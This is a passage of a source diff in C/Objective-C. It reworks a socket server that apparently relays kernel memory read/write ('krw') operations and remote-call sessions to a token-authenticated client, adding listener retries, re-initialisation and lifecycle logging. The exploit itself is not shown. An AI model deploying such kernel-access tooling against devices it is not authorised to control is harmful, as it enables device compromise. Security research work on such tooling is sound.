+                    reply.status = RCIOReadSessionBegin();
                     if (reply.status == KRWStatusOK)
-                        bulkSessionActive = YES;
+                        bulkSessionActive = !krw_uses_socket_carrier();
                 }
                 break;
             case RCDuoWorkerOpReadSessionEnd:
                 if (!request.address && !request.value && !request.length) {
-                    reply.status = krw_kread_bulk_session_end();
+                    reply.status = RCIOReadSessionEnd();
                     if (reply.status == KRWStatusOK)
                         bulkSessionActive = NO;
                 }
@@ -1361,15 +1537,128 @@ void RCDuoWorkerIOServer(void) {
         if (!RCIOTransfer(client, &reply, sizeof(reply), YES)) break;
         if (request.operation == RCDuoWorkerOpClose) break;
     }
-    int sessionEnd = krw_kread_bulk_session_end();
+    // Close the socket before draining the carrier so an abandoning client
+    // never waits on us and the kernel side is unblocked promptly.
+    close(client);
+    int sessionEnd = RCIOReadSessionEnd();
     if (sessionEnd != KRWStatusOK) {
         fprintf(stderr,
             "RC DUO WORKER_IO final_read_session_end=%d error=%s\n",
             sessionEnd, krw_last_error().UTF8String ?: "unknown");
     }
+    int drain = KRWStatusOK;
     if (usedCarrier && !terminalScript) {
-        int drain = krw_transport_quiesce(180000);
-        fprintf(stderr, "RC DUO WORKER_IO final_quiesce=%d\n", drain);
+        drain = krw_transport_quiesce(kRCDuoWorkerScriptQuiesceTimeoutMs);
     }
-    close(client);
+    atomic_store(&gRCDuoWorkerServingClient, 0);
+    RCIOLifecycleLog("session_closed listening=1 final_quiesce=%d", drain);
+}
+
+static int RCIOOpenListener(void) {
+    int listener = socket(AF_INET, SOCK_STREAM, 0);
+    if (listener < 0) return -1;
+    int reuse = 1;
+    setsockopt(listener, SOL_SOCKET, SO_REUSEADDR, &reuse, sizeof(reuse));
+    struct sockaddr_in address = RCIOAddress();
+    if (bind(listener, (struct sockaddr *)&address, sizeof(address)) < 0 ||
+        listen(listener, 1) < 0) {
+        int saved = errno;
+        close(listener);
+        errno = saved;
+        return -1;
+    }
+    return listener;
+}
+
+void RCDuoWorkerIOServer(void) {
+    uint8_t token[16] = {0};
+    if (!RCIOParseToken(token) ||
+        !krw_duo_remotecall_milestone_is_supported()) {
+        RCIOLifecycleLog("server_identity_or_token=FAIL");
+        atomic_store(&gRCDuoWorkerServerExited, YES);
+        return;
+    }
+    int init = krw_init(nil);
+    if (init != KRWStatusOK) {
+        RCIOLifecycleLog("server_init=%d", init);
+        atomic_store(&gRCDuoWorkerServerExited, YES);
+        return;
+    }
+    KRWInfo info = krw_info();
+    int listener = RCIOOpenListener();
+    if (listener < 0) {
+        RCIOLifecycleLog("listener_errno=%d", errno);
+        atomic_store(&gRCDuoWorkerServerExited, YES);
+        return;
+    }
+    RCIOLifecycleLog("ready=1 pid=%d", getpid());
+    unsigned listenerRetries = 0;
+    BOOL failureLogged = NO;
+    int listenerError = 0;
+    for (;;) {
+        if (listener < 0) {
+            if (listenerRetries >= kRCDuoWorkerListenerMaxRetries) {
+                RCIOLifecycleLog("server_relisten_limit=%u errno=%d",
+                                 listenerRetries, listenerError);
+                break;
+            }
+            ++listenerRetries;
+            usleep(kRCDuoWorkerListenerRetryDelayUs);
+            listener = RCIOOpenListener();
+            if (listener < 0) listenerError = errno;
+            continue;
+        }
+        fd_set set;
+        FD_ZERO(&set);
+        FD_SET(listener, &set);
+        struct timeval wait = {.tv_sec = 600};
+        int selected = select(listener + 1, &set, NULL, NULL, &wait);
+        if (selected < 0) {
+            if (errno == EINTR) continue;
+            if (!failureLogged) {
+                RCIOLifecycleLog("accept_wait=%d errno=%d", selected, errno);
+                failureLogged = YES;
+            }
+            listenerError = errno;
+            close(listener);
+            listener = -1;
+            continue;
+        }
+        if (selected == 0) {
+            // A full idle interval proves the listener survived. Allow a later
+            // suspension to report its own first failure once.
+            listenerRetries = 0;
+            failureLogged = NO;
+            continue;
+        }
+        int client = accept(listener, NULL, NULL);
+        if (client < 0) {
+            if (errno == EINTR) continue;
+            if (!failureLogged) {
+                RCIOLifecycleLog("accept_errno=%d", errno);
+                failureLogged = YES;
+            }
+            listenerError = errno;
+            close(listener);
+            listener = -1;
+            continue;
+        }
+        listenerRetries = 0;
+        failureLogged = NO;
+        // The app can background and krw_deinit() between sessions; refresh
+        // the KRW state per connection so the handshake matches the client.
+        if (!krw_is_ready()) {
+            int reinit = krw_init(nil);
+            if (reinit != KRWStatusOK) {
+                RCIOLifecycleLog("reinit=%d closing_client=1", reinit);
+                close(client);
+                continue;
+            }
+        }
+        info = krw_info();
+        RCIOServeConnection(client, token, info);
+    }
+    if (listener >= 0) close(listener);
+    RCIOLifecycleLog("server_exit");
+    atomic_store(&gRCDuoWorkerServerExited, YES);
 }
